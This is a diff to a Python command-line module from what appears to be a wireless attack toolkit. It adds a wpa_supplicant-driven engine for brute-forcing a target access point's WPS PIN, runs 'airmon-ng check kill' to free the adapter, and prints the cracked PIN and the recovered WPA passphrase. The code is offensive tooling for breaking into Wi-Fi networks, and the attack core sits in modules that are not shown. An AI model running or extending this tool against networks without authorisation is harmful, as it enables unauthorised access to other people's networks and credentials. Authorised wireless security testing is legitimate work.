@@ -11,10 +11,26 @@ Usage::
 from __future__ import annotations
 
 import argparse
+import subprocess
 import sys
 
 from ..wps import run_wps_attack, validate_pin
 from ._common import resolve_capability
+
+
+def _free_interface() -> None:
+    """Stop processes that would fight wpa_supplicant for the adapter.
+
+    NetHunter-standard: NetworkManager / stray wpa_supplicant hold the radio
+    and block our own managed-mode wpa_supplicant from associating.
+    """
+    try:
+        subprocess.run(
+            ["airmon-ng", "check", "kill"],
+            check=False, capture_output=True, timeout=20,
+        )
+    except (OSError, subprocess.SubprocessError):
+        pass
 
 
 def _load_pins(path: str) -> list[str]:
@@ -29,10 +45,11 @@ def _load_pins(path: str) -> list[str]:
 
 def main(args: argparse.Namespace) -> int:
     cap = resolve_capability(args)
+    engine = getattr(args, "engine", "supplicant")
 
-    if not cap.can_inject:
+    if engine == "inhouse" and not cap.can_inject:
         print(
-            f"error: {cap.iface} cannot inject frames (WPS attack requires injection)",
+            f"error: {cap.iface} cannot inject frames (in-house WPS attack requires injection)",
             file=sys.stderr,
         )
         return 1
@@ -51,20 +68,29 @@ def main(args: argparse.Namespace) -> int:
             file=sys.stderr,
         )
 
-    src_mac = cap.iface  # placeholder; real implementation reads iface MAC
     from ..capture import local_mac
 
     try:
         src_mac = local_mac(cap.iface)
-    except OSError as exc:
-        print(f"error: cannot read MAC for {cap.iface}: {exc}", file=sys.stderr)
-        return 1
+    except OSError:
+        src_mac = "00:00:00:00:00:00"  # supplicant reads its own MAC
+        if engine == "inhouse":
+            print(f"error: cannot read MAC for {cap.iface}", file=sys.stderr)
+            return 1
 
-    print(
-        "[experimental] live WPS attack is unverified on this hardware; "
-        "the crypto/protocol core is tested, the on-air transport is not",
-        file=sys.stderr,
-    )
+    if engine == "supplicant":
+        print(
+            "[info] engine=supplicant: driving wpa_supplicant WPS_REG "
+            "(association/EAP/crypto handled by the OS supplicant)",
+            file=sys.stderr,
+        )
+        _free_interface()
+    else:
+        print(
+            "[experimental] engine=inhouse: monitor-mode transport is "
+            "driver-dependent and unverified; crypto core is tested",
+            file=sys.stderr,
+        )
     scope = f"{len(pins)} PIN(s)" if pins is not None else "keyspace"
     print(
         f"[info] attacking {args.bssid} on {cap.iface} ({scope}, {args.duration:.0f}s)",
@@ -81,6 +107,8 @@ def main(args: argparse.Namespace) -> int:
         pins=pins,
         duration=args.duration,
         on_progress=progress,
+        engine=engine,
+        delay=getattr(args, "delay", 1.0),
     )
 
     for msg in result.messages:
@@ -88,6 +116,8 @@ def main(args: argparse.Namespace) -> int:
 
     if result.pin:
         print(f"CRACKED: WPS PIN = {result.pin}")
+        if result.passphrase:
+            print(f"CRACKED: WPA passphrase = {result.passphrase}")
         return 0
     print("WPS attack completed: no PIN found", file=sys.stderr)
     return 1
